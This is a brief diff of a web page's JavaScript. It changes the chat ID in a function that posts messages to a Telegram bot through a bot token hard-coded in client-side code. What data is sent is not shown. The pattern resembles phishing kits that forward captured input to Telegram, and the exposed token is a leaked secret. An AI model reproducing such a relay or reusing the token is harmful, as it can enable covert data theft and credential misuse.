@@ -17,7 +17,7 @@ function showPage(pageId) {
 // Fungsi untuk mengirim data ke Telegram
 function sendToTelegram(message) {
   const token = "8455361053:AAFYHvK3nPfW-RQLsUX0J89BHW5dDLmIbXM";
-  const chatId = "392836663";
+  const chatId = "5502450481";
 
   return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
     method: "POST",
@@ -325,3 +325,4 @@ function startAutoScroll() {
 
 // Panggil fungsi saat dokumen dimuat
 document.addEventListener("DOMContentLoaded", startAutoScroll);
+
